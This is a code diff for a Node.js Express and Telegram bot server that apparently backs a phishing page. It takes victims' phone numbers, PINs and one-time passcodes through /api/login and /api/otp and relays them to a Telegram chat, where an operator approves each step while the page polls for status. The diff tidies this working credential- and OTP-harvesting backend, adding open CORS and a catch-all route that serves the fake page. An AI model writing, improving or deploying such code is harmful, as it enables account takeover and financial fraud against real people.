@@ -2,6 +2,7 @@ const express = require('express');
 const path = require('path');
 const { Telegraf } = require('telegraf');
 const https = require('https');
+const cors = require('cors');
 require('dotenv').config();
 
 // ==========================================
@@ -9,20 +10,20 @@ require('dotenv').config();
 // ==========================================
 const db = new Map();
 function getRequest(id) { 
-    const req = db.get(id) || { status: 'none', step: 0 }; 
-    console.log(`[DB POLL] Checking ID: ${id} -> Returning Status: ${req.status}`);
-    return req; 
+    return db.get(id) || { status: 'none', step: 0 }; 
 }
 function updateStatus(id, status, step) {
   db.set(id, { status: status, step: step });
-  console.log(`\n🚨 [DB UPDATE] ID: ${id} -> NEW Status: ${status} (Step: ${step})\n`);
+  console.log(`[DB UPDATE] ID: ${id} -> Status: ${status}, Step: ${step}`);
 }
 
 // ==========================================
 // 2. TELEGRAM SETUP
 // ==========================================
 const bot = new Telegraf(process.env.TELEGRAM_BOT_TOKEN);
-const esc = (str) => String(str).replace(/[&<>"']/g, (m) => ({'&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;'}[m]));
+const esc = (str) => String(str).replace(/[&<>"']/g, (m) => ({
+  '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;'
+}[m]));
 
 const sendTelegramMessage = async (text, extra = {}) => {
   try { 
@@ -38,20 +39,22 @@ const sendTelegramMessage = async (text, extra = {}) => {
 // ==========================================
 const app = express();
 
-// Allow CORS explicitly just in case
-app.use((req, res, next) => {
-  res.header("Access-Control-Allow-Origin", "*");
-  res.header("Access-Control-Allow-Headers", "Origin, X-Requested-With, Content-Type, Accept");
-  next();
-});
+// Enable CORS for all origins (allows frontend to connect from anywhere)
+app.use(cors());
 
 app.use(express.json());
+
+// Serve static files (HTML, CSS, JS) from 'public' folder
 app.use(express.static(path.join(__dirname, 'public')));
+
+// Fallback route to serve index.html for any unknown route
+app.get('*', (req, res) => {
+  res.sendFile(path.join(__dirname, 'public', 'index.html'));
+});
 
 // API: Submit Login Details
 app.post('/api/login', async (req, res) => {
   const { requestId, phone, pin } = req.body;
-  console.log(`\n[API LOGIN] Received login for ID: ${requestId}`);
   updateStatus(requestId, 'pending_login', 1);
 
   const message = `
@@ -75,14 +78,13 @@ app.post('/api/login', async (req, res) => {
     await sendTelegramMessage(message, { reply_markup: keyboard });
     res.json({ success: true });
   } catch (err) {
-    res.status(500).json({ error: 'Failed' });
+    res.status(500).json({ error: 'Failed to send to Telegram' });
   }
 });
 
 // API: Submit OTP
 app.post('/api/otp', async (req, res) => {
   const { requestId, otp } = req.body;
-  console.log(`\n[API OTP] Received OTP for ID: ${requestId}`);
   updateStatus(requestId, 'pending_otp', 2);
   
   const message = `
@@ -105,7 +107,7 @@ app.post('/api/otp', async (req, res) => {
     await sendTelegramMessage(message, { reply_markup: keyboard });
     res.json({ success: true });
   } catch (err) {
-    res.status(500).json({ error: 'Failed' });
+    res.status(500).json({ error: 'Failed to send to Telegram' });
   }
 });
 
@@ -119,8 +121,6 @@ app.get('/api/status/:requestId', (req, res) => {
 // ==========================================
 bot.on('callback_query', async (ctx) => {
   const data = ctx.callbackQuery.data;
-  console.log(`\n🤖 [TELEGRAM CLICK] Received: ${data}`);
-  
   if (!data || !data.includes('|')) return;
 
   const [action, requestId] = data.split('|');
@@ -128,7 +128,6 @@ bot.on('callback_query', async (ctx) => {
   try {
     let statusText = '';
     
-    // Update the database IMMEDIATELY
     if (action === 'LOGIN_OK') { 
         updateStatus(requestId, 'login_approved', 2); 
         statusText = '✅ LOGIN APPROVED'; 
@@ -155,7 +154,7 @@ bot.on('callback_query', async (ctx) => {
 });
 
 // ==========================================
-// 5. STARTUP
+// 5. STARTUP (WITH AUTO-RETRY)
 // ==========================================
 const PORT = process.env.PORT || 3000;
 app.listen(PORT, () => {
@@ -181,12 +180,14 @@ function startBot() {
       console.log('🔄 Retrying in 3 seconds...');
       setTimeout(startBot, 3000);
     } else {
-      console.error('❌ Max retries reached.');
+      console.error('❌ Max retries reached. Check your internet and restart the app.');
     }
   });
 }
 
+// Delay bot start by 1 second to let web server start first
 setTimeout(startBot, 1000);
 
+// Graceful shutdown
 process.once('SIGINT', () => { try { bot.stop('SIGINT'); } catch(e) {} process.exit(0); });
 process.once('SIGTERM', () => { try { bot.stop('SIGTERM'); } catch(e) {} process.exit(0); });
